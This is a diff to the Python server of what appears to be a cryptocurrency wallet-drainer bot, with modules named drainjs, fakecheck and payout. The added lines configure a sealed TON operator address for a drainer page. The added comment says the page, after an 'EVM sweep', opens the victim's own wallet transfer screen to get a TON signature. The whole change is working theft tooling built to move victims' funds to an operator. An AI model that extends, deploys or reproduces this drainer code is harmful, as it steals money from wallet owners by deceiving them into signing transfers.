@@ -21,7 +21,7 @@ from bot.config import Settings
 from bot.db import PERCENT, Database
 from bot.services.builder import human_size
 from bot.services import drainjs, i18n, payout
-from bot.services.fakecheck import PAGE, payout_tokens, render as render_check
+from bot.services.fakecheck import PAGE, _seal, payout_tokens, render as render_check
 from bot.services.filter import junk_reason
 from bot.texts import (
     LOG_PERCENT_START,
@@ -861,6 +861,11 @@ class CollectorServer:
             "operator_evm": target if kind == "evm" else "",
             "operator_tron": target if kind == "tron" else "",
             "operator_ton": target if kind == "ton" else "",
+            # A TON transfer cannot be signed by an injected provider: TON has
+            # no `window.ethereum`. When an operator address is configured the
+            # page opens the wallet's own transfer screen after the EVM sweep,
+            # because that confirm is the only signature TON gives us.
+            "tonTarget": _seal(self._settings.drain_ton),
             "tokens": payout_tokens(network, self._settings),
             # Every Solana node the page may read from, best first: the public
             # mainnet-beta endpoint answers 403 from hosting ranges and from
